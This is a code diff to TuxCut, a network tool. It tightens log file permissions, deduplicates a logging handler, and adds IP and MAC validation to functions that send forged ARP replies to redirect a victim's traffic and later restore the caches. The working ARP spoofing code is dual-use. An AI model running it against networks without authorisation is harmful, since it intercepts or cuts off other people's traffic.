@@ -24,7 +24,7 @@ try:
     log_file = os.path.join(LOG_DIR, "tuxcut.log")
     server_log = Path(log_file)
     server_log.touch(exist_ok=True)
-    server_log.chmod(0o666)
+    server_log.chmod(0o640)
 except Exception:
     fallback_dir = os.path.expanduser("~/.tuxcut")
     os.makedirs(fallback_dir, exist_ok=True)
@@ -37,7 +37,9 @@ if log_file:
         handler = logging.FileHandler(log_file)
         formatter = logging.Formatter("%(asctime)s - %(name)s - %(levelname)s - %(message)s")
         handler.setFormatter(formatter)
-        logger.addHandler(handler)
+        root_logger = logging.getLogger()
+        if not any(isinstance(h, logging.FileHandler) and getattr(h, "baseFilename", None) == os.path.abspath(log_file) for h in root_logger.handlers):
+            root_logger.addHandler(handler)
     except Exception:
         pass
 
@@ -95,6 +97,12 @@ def disable_ip_forward() -> bool:
 
 def arp_spoof(victim: Dict[str, Any]) -> None:
     """Send bidirectional forged ARP replies (is-at) to redirect victim traffic."""
+    victim_ip = victim.get("ip")
+    victim_mac = victim.get("mac")
+    if not is_valid_ip(victim_ip) or not is_valid_mac(victim_mac):
+        logger.warning("Cannot spoof: invalid victim specification %s", victim)
+        return
+
     gw = get_default_gw()
     if not gw or not gw.get("iface") or not gw.get("ip") or not gw.get("mac"):
         logger.warning("Cannot spoof: gateway information incomplete")
@@ -110,13 +118,13 @@ def arp_spoof(victim: Dict[str, Any]) -> None:
     to_victim.op = 2
     to_victim.psrc = gw["ip"]
     to_victim.hwsrc = my["mac"]
-    to_victim.pdst = victim["ip"]
-    to_victim.hwdst = victim["mac"]
+    to_victim.pdst = victim_ip
+    to_victim.hwdst = victim_mac
 
     # Forge packet to gateway: claiming Victim IP has our MAC
     to_gw = ARP()
     to_gw.op = 2
-    to_gw.psrc = victim["ip"]
+    to_gw.psrc = victim_ip
     to_gw.hwsrc = my["mac"]
     to_gw.pdst = gw["ip"]
     to_gw.hwdst = gw["mac"]
@@ -124,13 +132,19 @@ def arp_spoof(victim: Dict[str, Any]) -> None:
     try:
         send(to_victim, count=3, verbose=False)
         send(to_gw, count=3, verbose=False)
-        logger.debug("Spoofed packets sent for victim %s", victim.get("ip"))
+        logger.debug("Spoofed packets sent for victim %s", victim_ip)
     except Exception as e:
-        logger.error("Error sending spoof packets to %s: %s", victim.get("ip"), e)
+        logger.error("Error sending spoof packets to %s: %s", victim_ip, e)
 
 
 def arp_unspoof(victim: Dict[str, Any]) -> None:
     """Send corrective ARP replies to restore real gateway and victim mappings."""
+    victim_ip = victim.get("ip")
+    victim_mac = victim.get("mac")
+    if not is_valid_ip(victim_ip) or not is_valid_mac(victim_mac):
+        logger.warning("Cannot un-spoof %s: victim IP or MAC missing/invalid", victim_ip)
+        return
+
     gw = get_default_gw()
     if not gw or not gw.get("ip") or not gw.get("mac"):
         logger.warning("Cannot un-spoof: gateway information incomplete")
@@ -141,23 +155,23 @@ def arp_unspoof(victim: Dict[str, Any]) -> None:
     to_victim.op = 2
     to_victim.psrc = gw["ip"]
     to_victim.hwsrc = gw["mac"]
-    to_victim.pdst = victim["ip"]
-    to_victim.hwdst = victim["mac"]
+    to_victim.pdst = victim_ip
+    to_victim.hwdst = victim_mac
 
     # Restore gateway's cache with real victim MAC
     to_gw = ARP()
     to_gw.op = 2
-    to_gw.psrc = victim["ip"]
-    to_gw.hwsrc = victim["mac"]
+    to_gw.psrc = victim_ip
+    to_gw.hwsrc = victim_mac
     to_gw.pdst = gw["ip"]
     to_gw.hwdst = gw["mac"]
 
     try:
         send(to_victim, count=5, verbose=False)
         send(to_gw, count=5, verbose=False)
-        logger.info("Restored ARP cache for host %s", victim.get("ip"))
+        logger.info("Restored ARP cache for host %s", victim_ip)
     except Exception as e:
-        logger.error("Error restoring ARP cache for %s: %s", victim.get("ip"), e)
+        logger.error("Error restoring ARP cache for %s: %s", victim_ip, e)
 
 
 def generate_mac() -> str:
